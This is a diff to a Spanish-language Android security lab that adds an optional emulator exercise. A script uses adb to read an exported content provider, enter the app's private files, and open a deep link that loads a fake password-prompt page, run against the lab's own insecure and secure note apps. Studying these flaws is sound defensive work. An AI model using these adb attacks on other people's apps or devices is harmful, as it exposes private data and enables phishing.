@@ -96,6 +96,8 @@ Android Asset Packaging Tool
 openjdk version "21
 ```
 
+**Si no ves eso:** sale `pull access denied for aurora-android` → la imagen no se construyó; puede ser una descarga cortada. Repite el `docker build`: la segunda vez sigue desde donde iba.
+
 El taller trabaja con `--network none`: una vez construido no necesita internet, y lo que analices tampoco puede usarlo.
 
 **Ejemplo 2 · La app, versión insegura**
@@ -854,7 +856,60 @@ LISTA PARA PUBLICAR: notas-segura.apk
 
 **Si no ves eso:** si `firmas.sh` no encuentra el original, construye la versión segura del Tema 3.
 
-**Lo que este laboratorio no cubre:** no se probó en un teléfono ni en un emulador. Por eso no verás aquí el tráfico real de la app ni los controles que dependen del chip. Las apps de iOS siguen principios parecidos (MASVS sirve para las dos), pero analizarlas exige un Mac con Xcode.
+**Opcional · Las mismas fallas en un Android de verdad (emulador)**
+
+Robolectric imita Android. Aquí atacas las dos aplicaciones desde afuera, como lo haría otra app. Necesitas un emulador encendido (Android Studio → Device Manager) y `adb` (el programa que le da órdenes a un Android desde tu computador). Trabaja solo con estas aplicaciones, que son tuyas.
+
+`android/atacar.sh`
+
+```bash
+#!/bin/bash
+# atacar.sh <insegura|segura>: instala la app en el emulador y la ataca desde afuera
+v=$1
+adb uninstall co.aurora.notas > /dev/null 2>&1
+adb install "salida/notas-$v.apk" > /dev/null
+echo '1. Leer las notas desde otro programa:'
+adb shell content query --uri content://co.aurora.notas 2>&1 | grep -oE 'Row.*|Permission Denial' | sed 's/^/   /'
+echo '2. Entrar a los archivos privados de la app:'
+adb shell run-as co.aurora.notas pwd 2>&1 | sed 's/^/   /'
+echo '3. Abrir una página ajena con un enlace:'
+: > visitas.txt
+adb shell am start -W -a android.intent.action.VIEW -d "'aurora://abrir?url=http://10.0.2.2:8099/premio.html'" > /dev/null
+sleep 10
+echo "   visitas que recibió la página ajena: $(grep -c 'GET /premio' visitas.txt)"
+```
+
+La página falsa la sirve tu propio computador; `10.0.2.2` es ese computador visto desde el emulador.
+
+```bash
+mkdir -p ajena && echo '<h1>Ganaste un premio</h1><p>Escribe tu clave</p>' > ajena/premio.html
+(python3 -u -m http.server 8099 -d ajena >> visitas.txt 2>&1 &)
+for v in insegura segura; do echo "[$v]"; bash atacar.sh $v; done
+```
+
+```salida
+[insegura]
+1. Leer las notas desde otro programa:
+   Row: 0 titulo=Médico, texto=cita el lunes
+   Row: 1 titulo=Banco, texto=llamar por el crédito
+2. Entrar a los archivos privados de la app:
+   /data/user/0/co.aurora.notas
+3. Abrir una página ajena con un enlace:
+   visitas que recibió la página ajena: 1
+[segura]
+1. Leer las notas desde otro programa:
+   Permission Denial
+2. Entrar a los archivos privados de la app:
+   run-as: package not debuggable: co.aurora.notas
+3. Abrir una página ajena con un enlace:
+   visitas que recibió la página ajena: 0
+```
+
+![La app insegura muestra, bajo su propio nombre, una página ajena que pide la clave](./figures/m17-enlace-emulador.png)
+
+La página ajena aparece bajo el nombre «Aurora Notas»: quien la vea cree que la clave la pide la app. En la segura, Android niega la lectura de las notas y el enlace se cierra sin cargar nada.
+
+**Lo que este laboratorio no cubre:** los controles que dependen del chip de un teléfono físico. Las apps de iOS siguen principios parecidos (MASVS sirve para las dos), pero analizarlas exige un Mac con Xcode.
 
 **Para ir más allá:** [MASVS, estándar de OWASP](https://mas.owasp.org/MASVS/) · [Buenas prácticas de seguridad (Android)](https://developer.android.com/privacy-and-security/security-tips) · [Configuración de red](https://developer.android.com/privacy-and-security/security-config) · [Robolectric](https://robolectric.org/) · [Firma de apps](https://source.android.com/docs/security/features/apksigning)
 
